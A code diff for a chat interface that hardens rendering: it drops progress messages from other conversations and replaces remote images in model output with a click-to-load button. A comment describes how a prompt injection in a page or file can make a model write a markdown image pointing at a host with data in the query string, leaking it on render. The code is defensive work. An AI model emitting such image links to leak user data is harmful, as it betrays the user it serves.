@@ -83,6 +83,10 @@ window.vernaUI = {
   onMenuExpired(id) { closeInteractiveMenu(id); },
 
   onProgressoAutonomo(payload) {
+    // Another client's turn in this conversation must not land in this one.
+    if (payload.conversation_id != null && payload.conversation_id !== conversaAtivaId) return;
+    if (payload.ui_request_id != null && activeTextGeneration !== null
+        && payload.ui_request_id !== activeTextGeneration) return;
     addMessage("progresso", payload.texto);
   },
 
@@ -335,6 +339,42 @@ function normalizarUrlVisual(url, imagem = false) {
 }
 
 
+// Remote images in model output are a data-exfiltration channel: a prompt
+// injection in a page or file can make the model write ![](https://host/?d=...)
+// and the request would go out on render, again on every history reload.
+// DOMPurify parses in an inert document, so stripping the src there means no
+// request is made; the user can still load one image explicitly.
+const REMOTE_IMAGE_ATTR = 'data-verna-remote-src';
+if (window.DOMPurify && !window.__vernaRemoteImageHook) {
+  window.__vernaRemoteImageHook = true;
+  DOMPurify.addHook('afterSanitizeAttributes', (node) => {
+    if (node.nodeName === 'IMG' && /^https?:/i.test(node.getAttribute('src') || '')) {
+      node.setAttribute(REMOTE_IMAGE_ATTR, node.getAttribute('src'));
+      node.removeAttribute('src');
+    }
+  });
+}
+
+function remoteImagePlaceholder(image) {
+  const url = image.getAttribute(REMOTE_IMAGE_ATTR);
+  let host = url;
+  try { host = new URL(url).host; } catch (_) { /* keep the raw text */ }
+  const button = document.createElement('button');
+  button.type = 'button';
+  button.className = 'remote-image-load';
+  button.textContent = `Carregar imagem externa (${host})`;
+  button.title = url;
+  button.addEventListener('click', () => {
+    const loaded = document.createElement('img');
+    loaded.alt = image.getAttribute('alt') || '';
+    loaded.className = 'chat-image';
+    loaded.referrerPolicy = 'no-referrer';
+    loaded.src = url;
+    button.replaceWith(loaded);
+  }, {once: true});
+  return button;
+}
+
 function renderizarTextoFormatado(container, texto) {
   window.vernaDiagnostics?.count('markdown');
   if (window.marked && window.DOMPurify) {
@@ -348,6 +388,7 @@ function renderizarTextoFormatado(container, texto) {
       else { link.target = '_blank'; link.rel = 'noopener noreferrer'; }
     }
     for (const image of container.querySelectorAll('img')) {
+      if (image.hasAttribute(REMOTE_IMAGE_ATTR)) { image.replaceWith(remoteImagePlaceholder(image)); continue; }
       const src = normalizarUrlVisual(image.getAttribute('src'), true);
       if (!src) image.remove();
       else { image.src = src; image.loading = 'lazy'; image.className = 'chat-image'; }
@@ -373,7 +414,12 @@ function renderizarTextoFormatado(container, texto) {
 
     if (encontrado[2] !== undefined) {
       const src = normalizarUrlVisual(encontrado[2], true);
-      if (src) {
+      if (src && /^https?:/i.test(src)) {
+        const remote = document.createElement("img");
+        remote.setAttribute(REMOTE_IMAGE_ATTR, src);
+        remote.alt = encontrado[1] || "";
+        container.appendChild(remoteImagePlaceholder(remote));
+      } else if (src) {
         const imagem = document.createElement("img");
         imagem.className = "chat-image";
         imagem.src = src;
